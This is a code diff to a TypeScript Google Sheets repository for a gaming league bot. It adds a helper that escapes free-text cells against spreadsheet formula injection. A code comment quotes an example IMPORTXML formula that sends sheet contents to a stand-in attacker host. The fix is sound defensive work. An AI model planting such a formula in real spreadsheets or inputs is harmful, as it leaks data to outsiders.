@@ -17,6 +17,16 @@ import {
   WriteResult,
 } from "./league-data.repository";
 
+/**
+ * Rows are appended with valueInputOption=USER_ENTERED, so Sheets parses each
+ * cell as if someone typed it. A free-text value starting with = + - @ (or a
+ * tab/CR) would run as a formula, e.g. `=IMPORTXML("https://attacker/?"&A1:Z50,"//x")`
+ * leaks sheet contents when an admin opens it. A leading ' makes Sheets store
+ * the cell as plain text; the ' isn't displayed and isn't returned on read.
+ */
+export const sheetText = (s: string): string =>
+  /^[=+\-@\t\r]/.test(s) ? `'${s}` : s;
+
 export class LeagueSheetRepository implements LeagueDataRepository {
   /**
    * @param sheets e.g. `new GoogleSheetsClient(serviceAccountKeyJson)`; the
@@ -56,14 +66,14 @@ export class LeagueSheetRepository implements LeagueDataRepository {
     const values = [
       [
         new Date().toISOString(),
-        teamName,
-        teamNoDays,
-        teamCompKnowledge,
+        sheetText(teamName),
+        sheetText(teamNoDays),
+        sheetText(teamCompKnowledge),
         `${returningPlayersCount} returning players`,
         ...this.convertSheetsPlayer(player1),
         ...this.convertSheetsPlayer(player2),
         ...this.convertSheetsPlayer(player3),
-        additionalComments,
+        sheetText(additionalComments),
       ],
     ];
 
@@ -108,13 +118,13 @@ export class LeagueSheetRepository implements LeagueDataRepository {
       [
         new Date().toISOString(),
         teamDivision,
-        teamName,
+        sheetText(teamName),
         weekNumber,
         ...this.convertSubRequestPlayer(playerOut),
         ...this.convertSubRequestPlayer(playerIn),
         playerInDivision,
-        additionalComments,
-        `${commandUser.displayName} (${commandUser.id})`,
+        sheetText(additionalComments),
+        sheetText(`${commandUser.displayName} (${commandUser.id})`),
       ],
     ];
 
@@ -152,11 +162,11 @@ export class LeagueSheetRepository implements LeagueDataRepository {
       [
         new Date().toISOString(),
         teamDivision,
-        teamName,
+        sheetText(teamName),
         ...this.convertSubRequestPlayer(playerOut),
         ...this.convertSubRequestPlayer(playerIn),
-        additionalComments,
-        `${commandUser.displayName} (${commandUser.id})`,
+        sheetText(additionalComments),
+        sheetText(`${commandUser.displayName} (${commandUser.id})`),
       ],
     ];
 
@@ -219,9 +229,9 @@ export class LeagueSheetRepository implements LeagueDataRepository {
 
   private convertSheetsPlayer(player: SheetsPlayer): (string | number)[] {
     return [
-      player.name,
+      sheetText(player.name),
       player.discordId,
-      player.overstatLink ?? "No overstat",
+      sheetText(player.overstatLink ?? "No overstat"),
       VesaDivision[player.previous_season_vesa_division],
       PlayerRank[player.rank],
       Platform[player.platform],
@@ -231,8 +241,8 @@ export class LeagueSheetRepository implements LeagueDataRepository {
 
   private convertSubRequestPlayer(player: LeaguePlayer): (string | number)[] {
     return [
-      `${player.name} (${player.discordId})`,
-      player.overstatLink ?? "No overstat",
+      sheetText(`${player.name} (${player.discordId})`),
+      sheetText(player.overstatLink ?? "No overstat"),
     ];
   }
 }
